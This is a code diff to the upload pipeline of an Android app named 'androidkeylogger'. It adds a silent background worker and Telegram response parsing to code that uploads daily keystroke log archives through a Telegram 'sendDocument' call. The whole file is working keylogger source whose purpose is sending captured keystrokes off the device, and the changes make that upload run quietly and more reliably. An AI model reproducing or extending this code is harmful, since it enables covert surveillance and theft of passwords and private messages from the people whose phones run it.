@@ -2,6 +2,7 @@ package com.bshu2.androidkeylogger
 
 import android.content.Context
 import android.util.Log
+import com.bshu2.androidkeylogger.data.TelegramResponse
 import java.io.BufferedReader
 import java.io.ByteArrayOutputStream
 import java.io.File
@@ -15,6 +16,7 @@ import java.nio.charset.StandardCharsets
 import java.text.SimpleDateFormat
 import java.util.Date
 import java.util.Locale
+import java.util.concurrent.Executors
 
 /**
  * Rotate/upload/prune pipeline. Every method is blocking; call from a worker.
@@ -29,8 +31,12 @@ object UploadPipeline {
     private const val MAX_CHUNK_BYTES = 8L * 1024L * 1024L
     private const val MAX_UPLOAD_BYTES = 45L * 1024L * 1024L
     private const val ARCHIVE_KEEP_DAYS = 2
+    private const val MAX_ERROR_CHARS = 300
 
     private val DAILY_ARCHIVE = Regex("keylog_\\d{8}\\.txt")
+    private val worker = Executors.newSingleThreadExecutor { runnable ->
+        Thread(runnable, "keylogger-pipeline").apply { isDaemon = true }
+    }
 
     fun logDir(ctx: Context): File {
         val dir = ctx.getExternalFilesDir(null) ?: ctx.filesDir
@@ -51,6 +57,18 @@ object UploadPipeline {
         if (upload) uploadOutbox(ctx, config)
         pruneArchives(ctx)
         Prefs.markRun(ctx)
+    }
+
+    /** Fire-and-forget pipeline pass for UI and receiver entry points. */
+    fun runAsync(ctx: Context) {
+        val app = ctx.applicationContext
+        worker.execute {
+            try {
+                run(app)
+            } catch (e: Exception) {
+                Log.e(TAG, "async pipeline failed", e)
+            }
+        }
     }
 
     fun append(file: File, line: String) {
@@ -232,17 +250,30 @@ object UploadPipeline {
                 os.flush()
             }
             val code = conn.responseCode
+            val body = responseBody(conn, code)
             if (code < 200 || code >= 300) {
-                Log.e(TAG, "sendDocument http=$code")
+                Log.e(TAG, "sendDocument http=$code error=${body.take(MAX_ERROR_CHARS)}")
                 return false
             }
-            Log.d(TAG, "sendDocument ok http=$code file=${file.name} bytes=${file.length()}")
+            val messageId = TelegramResponse.messageId(body) ?: "-"
+            Log.d(TAG, "sendDocument ok http=$code message_id=$messageId file=${file.name} bytes=${file.length()}")
             return true
         } catch (e: Exception) {
             Log.e(TAG, "sendDocument failed", e)
             return false
         } finally {
             conn?.disconnect()
+        }
+    }
+
+    private fun responseBody(conn: HttpURLConnection, code: Int): String {
+        val stream = if (code in 200..299) conn.inputStream else conn.errorStream
+        if (stream == null) return ""
+        return try {
+            stream.bufferedReader(StandardCharsets.UTF_8).use { it.readText() }
+        } catch (e: Exception) {
+            Log.w(TAG, "could not read response body", e)
+            ""
         }
     }
 
